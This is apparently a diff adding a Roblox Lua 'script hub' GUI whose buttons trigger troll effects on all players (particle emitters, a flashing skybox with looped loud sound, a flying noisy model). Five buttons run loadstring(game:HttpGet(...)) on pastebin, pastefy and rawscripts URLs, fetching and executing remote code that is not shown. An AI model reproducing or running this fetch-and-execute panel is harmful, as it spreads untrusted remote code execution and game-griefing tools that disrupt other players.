+mlg.Position = UDim2.new(0,0,0,26)
+mlg.Rotation = 0
+mlg.BackgroundColor3 = Color3.fromRGB(255,255,255)
+mlg.BackgroundTransparency = 1
+mlg.BorderSizePixel = 0
+mlg.BorderColor3 = Color3.fromRGB(27,42,53)
+mlg.Text = [[mlg particle.txt]]
+mlg.TextColor3 = Color3.fromRGB(27,42,53)
+mlg.TextTransparency = 0
+mlg.TextSize = 6
+mlg.TextWrapped = false
+mlg.TextScaled = false
+mlg.Font = Enum.Font.Legacy
+mlg.TextXAlignment = Enum.TextXAlignment.Center
+mlg.TextYAlignment = Enum.TextYAlignment.Center
+mlg.MouseButton1Click:Connect(function()
+game.Players.PlayerAdded:Connect(function(player)
+    player.CharacterAdded:Connect(function(character)
+        local torso = character:FindFirstChild("Torso") or character:FindFirstChild("UpperTorso")
+        if torso then
+            local pe = Instance.new("ParticleEmitter", torso)
+            pe.Texture = "rbxassetid://8979672"
+            pe.VelocitySpread = 50
+            
+            local se = Instance.new("ParticleEmitter", torso)
+            se.Texture = "rbxassetid://176067516"
+            se.VelocitySpread = 50
+            
+            local fe = Instance.new("ParticleEmitter", torso)
+            fe.Texture = "rbxassetid://179012130"
+            fe.VelocitySpread = 50
+        end
+    end)
+end)
+
+for _, player in pairs(game.Players:GetPlayers()) do
+    if player.Character then
+        local torso = player.Character:FindFirstChild("Torso") or player.Character:FindFirstChild("UpperTorso")
+        if torso then
+            local pe = Instance.new("ParticleEmitter", torso)
+            pe.Texture = "rbxassetid://8979672"
+            pe.VelocitySpread = 50
+            
+            local se = Instance.new("ParticleEmitter", torso)
+            se.Texture = "rbxassetid://176067516"
+            se.VelocitySpread = 50
+            
+            local fe = Instance.new("ParticleEmitter", torso)
+            fe.Texture = "rbxassetid://179012130"
+            fe.VelocitySpread = 50
+        end
+    end
+end
+end)
+
+local primadona_ = Instance.new('TextButton')
+primadona_.Parent = ScrollingFrame
+primadona_.Visible = true
+primadona_.Size = UDim2.new(0,112,0,10)
+primadona_.Position = UDim2.new(0,0,0,46)
+primadona_.Rotation = 0
+primadona_.BackgroundColor3 = Color3.fromRGB(255,255,255)
+primadona_.BackgroundTransparency = 1
+primadona_.BorderSizePixel = 0
+primadona_.BorderColor3 = Color3.fromRGB(27,42,53)
+primadona_.Text = [[primadona.txt]]
+primadona_.TextColor3 = Color3.fromRGB(27,42,53)
+primadona_.TextTransparency = 0
+primadona_.TextSize = 6
+primadona_.TextWrapped = false
+primadona_.TextScaled = false
+primadona_.Font = Enum.Font.Legacy
+primadona_.TextXAlignment = Enum.TextXAlignment.Center
+primadona_.TextYAlignment = Enum.TextYAlignment.Center
+primadona_.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://pastebin.com/raw/37iQzQp3"))()
+end)
+
+local spooky = Instance.new('TextButton')
+spooky.Parent = ScrollingFrame
+spooky.Visible = true
+spooky.Size = UDim2.new(0,112,0,14)
+spooky.Position = UDim2.new(0,0,0,0)
+spooky.Rotation = 0
+spooky.BackgroundColor3 = Color3.fromRGB(255,255,255)
+spooky.BackgroundTransparency = 1
+spooky.BorderSizePixel = 0
+spooky.BorderColor3 = Color3.fromRGB(27,42,53)
+spooky.Text = [[spooky scary skeleton.txt]]
+spooky.TextColor3 = Color3.fromRGB(27,42,53)
+spooky.TextTransparency = 0
+spooky.TextSize = 6
+spooky.TextWrapped = false
+spooky.TextScaled = false
+spooky.Font = Enum.Font.Legacy
+spooky.TextXAlignment = Enum.TextXAlignment.Center
+spooky.TextYAlignment = Enum.TextYAlignment.Center
+spooky.MouseButton1Click:Connect(function()
+    local Lighting = game:GetService("Lighting")
+
+    local images = {
+        "rbxassetid://169585459",
+        "rbxassetid://169585475",
+        "rbxassetid://169585485",
+        "rbxassetid://169585502",
+        "rbxassetid://169585515",
+        "rbxassetid://169585502",
+        "rbxassetid://169585485",
+        "rbxassetid://169585475"
+    }
+
+    local Spooky = Instance.new("Sound", workspace)
+    Spooky.SoundId = "rbxassetid://95156028272944"
+    Spooky.Volume = 10
+    Spooky.Looped = true
+    Spooky.PlaybackSpeed = 0.2
+    Spooky:Play()
+
+    local Sky = Instance.new("Sky", Lighting)
+
+    task.spawn(function()
+        while Sky.Parent do
+            for _,img in ipairs(images) do
+                Sky.SkyboxBk = img
+                Sky.SkyboxDn = img
+                Sky.SkyboxFt = img
+                Sky.SkyboxLf = img
+                Sky.SkyboxRt = img
+                Sky.SkyboxUp = img
+                task.wait(0.08)
+            end
+        end
+    end) 
+end)
+
+local uzi = Instance.new('TextButton')
+uzi.Parent = ScrollingFrame
+uzi.Visible = true
+uzi.Size = UDim2.new(0,112,0,10)
+uzi.Position = UDim2.new(0,0,0,186)
+uzi.Rotation = 0
+uzi.BackgroundColor3 = Color3.fromRGB(255,255,255)
+uzi.BackgroundTransparency = 1
+uzi.BorderSizePixel = 0
+uzi.BorderColor3 = Color3.fromRGB(27,42,53)
+uzi.Text = [[dev uzi.txt]]
+uzi.TextColor3 = Color3.fromRGB(27,42,53)
+uzi.TextTransparency = 0
+uzi.TextSize = 6
+uzi.TextWrapped = false
+uzi.TextScaled = false
+uzi.Font = Enum.Font.Legacy
+uzi.TextXAlignment = Enum.TextXAlignment.Center
+uzi.TextYAlignment = Enum.TextYAlignment.Center
+uzi.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://pastefy.app/AvRGHJSZ/raw"))()
+end)
+
+local john_doe_ = Instance.new('TextButton')
+john_doe_.Parent = ScrollingFrame
+john_doe_.Visible = true
+john_doe_.Size = UDim2.new(0,112,0,10)
+john_doe_.Position = UDim2.new(0,0,0,146)
+john_doe_.Rotation = 0
+john_doe_.BackgroundColor3 = Color3.fromRGB(255,255,255)
+john_doe_.BackgroundTransparency = 1
+john_doe_.BorderSizePixel = 0
+john_doe_.BorderColor3 = Color3.fromRGB(27,42,53)
+john_doe_.Text = [[john doe.txt]]
+john_doe_.TextColor3 = Color3.fromRGB(27,42,53)
+john_doe_.TextTransparency = 0
+john_doe_.TextSize = 6
+john_doe_.TextWrapped = false
+john_doe_.TextScaled = false
+john_doe_.Font = Enum.Font.Legacy
+john_doe_.TextXAlignment = Enum.TextXAlignment.Center
+john_doe_.TextYAlignment = Enum.TextYAlignment.Center
+john_doe_.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-John-doe-script-by-g00byd0lan-10381"))()
+end)
+
+local panis = Instance.new('TextButton')
+panis.Parent = ScrollingFrame
+panis.Visible = true
+panis.Size = UDim2.new(0,112,0,10)
+panis.Position = UDim2.new(0,0,0,76)
+panis.Rotation = 0
+panis.BackgroundColor3 = Color3.fromRGB(255,255,255)
+panis.BackgroundTransparency = 1
+panis.BorderSizePixel = 0
+panis.BorderColor3 = Color3.fromRGB(27,42,53)
+panis.Text = [[pootis.txt]]
+panis.TextColor3 = Color3.fromRGB(27,42,53)
+panis.TextTransparency = 0
+panis.TextSize = 6
+panis.TextWrapped = false
+panis.TextScaled = false
+panis.Font = Enum.Font.Legacy
+panis.TextXAlignment = Enum.TextXAlignment.Center
+panis.TextYAlignment = Enum.TextYAlignment.Center
+panis.MouseButton1Click:Connect(function()
+    Player = game:GetService("Players").LocalPlayer
+Character = Player.Character 
+PlayerGui = Player.PlayerGui 
+Backpack = Player.Backpack 
+Torso = Character.Torso 
+Head = Character.Head 
+LeftArm = Character["Left Arm"] 
+LeftLeg = Character["Left Leg"] 
+RightArm = Character["Right Arm"] 
+RightLeg = Character["Right Leg"] 
+LS = Torso["Left Shoulder"] 
+LH = Torso["Left Hip"] 
+RS = Torso["Right Shoulder"] 
+RH = Torso["Right Hip"] 
+ 
+if (className ~= "HopperBin") then 
+Tool = Instance.new("HopperBin") 
+Tool.Parent = Backpack 
+Tool.Name = "Painis" 
+script.Parent = Tool 
+end 
+Bin = script.Parent 
+ 
+so = function(id,par,vol,pit) 
+coroutine.resume(coroutine.create(function()
+local sou = Instance.new("Sound",par or workspace)
+sou.Volume=vol
+sou.Pitch=pit or 1
+sou.SoundId=id
+wait() 
+sou:play() 
+wait(6) 
+sou:Remove() 
+end))
+end
+ 
+function ob1d(mouse) 
+size=0.5
+mode=1
+color=BrickColor.new(Color3.new(math.random(),math.random(),math.random())) 
+mo=Instance.new("Model") 
+mo.Name="EEEEUGH HA HA HAAAAA" 
+mo.Parent=workspace 
+game.Debris:AddItem(mo,10)
+p=Instance.new("Seat") 
+p.Name="Torso" 
+p.Size=Vector3.new(14,50,14)*size
+p.BrickColor=color
+m=Instance.new("SpecialMesh") 
+m.Parent=p 
+p.Name="Torso" 
+p.Parent=mo 
+p=Instance.new("Seat") 
+p.Shape="Ball" 
+p.Size=Vector3.new(24,24,24)*size
+p.BrickColor=color
+p.Name="Legball" 
+for i=1, 10 do 
+lol=Instance.new("Seat") 
+lol.BrickColor=BrickColor:Black() 
+lol.Name="SEE?" 
+lol.Parent=mo 
+lol.Size=Vector3.new(1,math.random(30,40),1) *size
+w=Instance.new("Weld") 
+w.Part0=p 
+w.Part1=lol 
+w.C0=CFrame.new(0,0,0)*CFrame.fromEulerAnglesXYZ(math.random(-10,10),math.random(-10,10),math.random(-10,10)) 
+w.Parent=w.Part0 
+end 
+p.Parent=mo 
+w=Instance.new("Weld") 
+w.Part0=mo.Torso 
+w.Part1=p 
+w.C0=CFrame.new(16*(size/2),-48*(size/2),0) 
+w.Parent=w.Part0 
+p=Instance.new("Seat") 
+p.Shape="Ball" 
+p.Size=Vector3.new(24,24,24)*size
+p.BrickColor=color
+p.Name="Legball" 
+for i=1, 10 do 
+lol=Instance.new("Seat") 
+lol.BrickColor=BrickColor:Black() 
+lol.Name="SEE?" 
+lol.Parent=mo 
+lol.Size=Vector3.new(1,math.random(30,40),1) *size
+w=Instance.new("Weld") 
+w.Part0=p 
+w.Part1=lol 
+w.C0=CFrame.new(0,0,0)*CFrame.fromEulerAnglesXYZ(math.random(-10,10),math.random(-10,10),math.random(-10,10)) 
+w.Parent=w.Part0 
+end 
+p.Parent=mo 
+w=Instance.new("Weld") 
+w.Part0=mo.Torso 
+w.Part1=p 
+w.C0=CFrame.new(-16*(size/2),-48*(size/2),0) 
+w.Parent=w.Part0 
+p=Instance.new("Seat") 
+p.Shape="Ball" 
+p.Size=Vector3.new(21,15,21)*size
+p.BrickColor=color
+p.Name="Legball" 
+for i=1, 10 do 
+lol=Instance.new("Seat") 
+lol.BrickColor=BrickColor:Black() 
+lol.Name="SEE?" 
+lol.Parent=mo 
+lol.Size=Vector3.new(1,math.random(30,40),1) *size
+w=Instance.new("Weld") 
+w.Part0=p 
+w.Part1=lol 
+w.C0=CFrame.new(0,0,0)*CFrame.fromEulerAnglesXYZ(math.random(-10,10),math.random(-10,10),math.random(-10,10)) 
+w.Parent=w.Part0 
+end 
+p.Parent=mo 
+w=Instance.new("Weld") 
+w.Part0=mo.Torso 
+w.Part1=p 
+w.C0=CFrame.new(0,60*(size/2),0) 
+m=Instance.new("SpecialMesh") 
+m.Parent=p 
+p.Name="Head" 
+w.Parent=w.Part0 
+s=Instance.new("Sound")
+s.Parent=mo.Torso
+s.Volume=100
+s.Pitch=1
+s.SoundId="http://www.roblox.com/asset/?id=149779810"
+s.Looped=true
+s:play()
+coroutine.resume(coroutine.create(function(Part)
+while Part.Parent~=nil do
+wait(math.random())
+--[[derp=math.random(1,11)
+if derp==1 then
+so("http://www.roblox.com/asset/?id=151172618",Part,100,math.random(0,2)+math.random()) --PINGAS
+elseif derp==2 then
+so("http://www.roblox.com/asset/?id=148636758",Part,100,math.random(0,2)+math.random()) --POOTIS
+elseif derp==3 then
+so("http://www.roblox.com/asset/?id=132026302",Part,100,math.random(0,2)+math.random()) --MEEM
+elseif derp==4 then
+so("http://www.roblox.com/asset/?id=131228548",Part,100,math.random(0,2)+math.random()) --GET OVER HERE
+elseif derp==5 then
+so("http://www.roblox.com/asset/?id=131554451",Part,100,math.random(0,2)+math.random()) --DED
+elseif derp==6 then
+so("http://www.roblox.com/asset/?id=130818264",Part,0.5,math.random(0,2)+math.random()) --ALL TOASTERS
+elseif derp==7 then
+so("http://www.roblox.com/asset/?id=131313234",Part,100,math.random(0,2)+math.random()) --BOOM HEDSHOT
+elseif derp==8 then
+so("http://www.roblox.com/asset/?id=130770819",Part,100,math.random(0,2)+math.random()) --I SELL PROPANE
+elseif derp==9 then
+so("http://www.roblox.com/asset/?id=130776108",Part,100,math.random(0,2)+math.random()) --OM NOM NOM
+elseif derp==10 then
+so("http://www.roblox.com/asset/?id=130768126",Part,100,math.random(0,2)+math.random()) --DRINK YO PRUNE JUICE
+elseif derp==11 then
+so("http://www.roblox.com/asset/?id=130815729",Part,100,math.random(0,2)+math.random()) --NOPE.AVI
+end]]
+so("http://www.roblox.com/asset/?id=148636758",Part,100,1) --GOTTA GO FAST
+end
+end),mo.Torso)
+--[[mo:MoveTo(Vector3.new(math.random(-300,300),60,math.random(-300,300))) 
+mo.Torso.CFrame=mo.Torso.CFrame*CFrame.fromEulerAnglesXYZ(math.random(-50,50),math.random(-50,50),math.random(-50,50))
+]]
+--mo:MoveTo(Vector3.new(0,60,0)) 
+mo.Torso.CFrame=mo.Torso.CFrame*Torso.CFrame*CFrame.new(0,0,-50*size)*CFrame.fromEulerAnglesXYZ(-1.57,0,0)
+mo.Torso.Velocity=mouse.Hit.lookVector * 400
+coroutine.resume(coroutine.create(function(Part)
+while true do
+wait(math.random(0,1)+math.random())
+Part.RotVelocity=Vector3.new(math.random(-40,40),math.random(-40,40),math.random(-40,40)) 
+--Part.RotVelocity=Vector3.new(math.random(-5,5),math.random(-5,5),math.random(-5,5)) 
+end
+end),mo.Torso)
+end 
+ 
+function ob1u(mouse) 
+end 
+ 
+buttonhold = false 
+ 
+function key(key,mouse) 
+end 
+ 
+function key2(key,mouse) 
+end 
+ 
+function s(mouse) 
+mouse.Button1Down:connect(function() ob1d(mouse) end) 
+mouse.Button1Up:connect(function() ob1u(mouse) end) 
+mouse.KeyDown:connect(key) 
+mouse.KeyUp:connect(key2) 
+end 
+ 
+function ds(mouse) 
+end 
+ 
+Bin.Selected:connect(s) 
+Bin.Deselected:connect(ds)
+end)
+
+local ssp = Instance.new('TextButton')
+ssp.Parent = ScrollingFrame
+ssp.Visible = true
+ssp.Size = UDim2.new(0,112,0,10)
+ssp.Position = UDim2.new(0,0,0,166)
+ssp.Rotation = 0
+ssp.BackgroundColor3 = Color3.fromRGB(255,255,255)
+ssp.BackgroundTransparency = 1
+ssp.BorderSizePixel = 0
+ssp.BorderColor3 = Color3.fromRGB(27,42,53)
+ssp.Text = [[secret service panel.txt]]
+ssp.TextColor3 = Color3.fromRGB(27,42,53)
+ssp.TextTransparency = 0
+ssp.TextSize = 6
+ssp.TextWrapped = false
+ssp.TextScaled = false
+ssp.Font = Enum.Font.Legacy
+ssp.TextXAlignment = Enum.TextXAlignment.Center
+ssp.TextYAlignment = Enum.TextYAlignment.Center
+ssp.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://pastefy.app/XHqVeb0d/raw"))()
+end)
+
+local anonymous_ = Instance.new('TextButton')
+anonymous_.Parent = ScrollingFrame
+anonymous_.Visible = true
+anonymous_.Size = UDim2.new(0,112,0,10)
+anonymous_.Position = UDim2.new(0,0,0,36)
+anonymous_.Rotation = 0
+anonymous_.BackgroundColor3 = Color3.fromRGB(255,255,255)
+anonymous_.BackgroundTransparency = 1
+anonymous_.BorderSizePixel = 0
+anonymous_.BorderColor3 = Color3.fromRGB(27,42,53)
+anonymous_.Text = [[anonymous particle.txt]]
+anonymous_.TextColor3 = Color3.fromRGB(27,42,53)
+anonymous_.TextTransparency = 0
+anonymous_.TextSize = 6
+anonymous_.TextWrapped = false
+anonymous_.TextScaled = false
+anonymous_.Font = Enum.Font.Legacy
+anonymous_.TextXAlignment = Enum.TextXAlignment.Center
+anonymous_.TextYAlignment = Enum.TextYAlignment.Center
+anonymous_.MouseButton1Click:Connect(function()
+for i, v in pairs(game.Players:GetChildren()) do
+emit = Instance.new("ParticleEmitter")
+emit.Parent = v.Character.Torso
+emit.Texture = "http://www.roblox.com/asset/?id=127476787"
+emit.VelocitySpread = 50
+end
+end)
+
+local goner = Instance.new('TextButton')
+goner.Parent = ScrollingFrame
+goner.Visible = true
+goner.Size = UDim2.new(0,112,0,10)
+goner.Position = UDim2.new(0,0,0,96)
+goner.Rotation = 0
+goner.BackgroundColor3 = Color3.fromRGB(255,255,255)
+goner.BackgroundTransparency = 1
+goner.BorderSizePixel = 0
+goner.BorderColor3 = Color3.fromRGB(27,42,53)
+goner.Text = [[goner.txt]]
+goner.TextColor3 = Color3.fromRGB(27,42,53)
+goner.TextTransparency = 0
+goner.TextSize = 6
+goner.TextWrapped = false
+goner.TextScaled = false
+goner.Font = Enum.Font.Legacy
+goner.TextXAlignment = Enum.TextXAlignment.Center
+goner.TextYAlignment = Enum.TextYAlignment.Center
+goner.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Goner-47954"))()
+end)
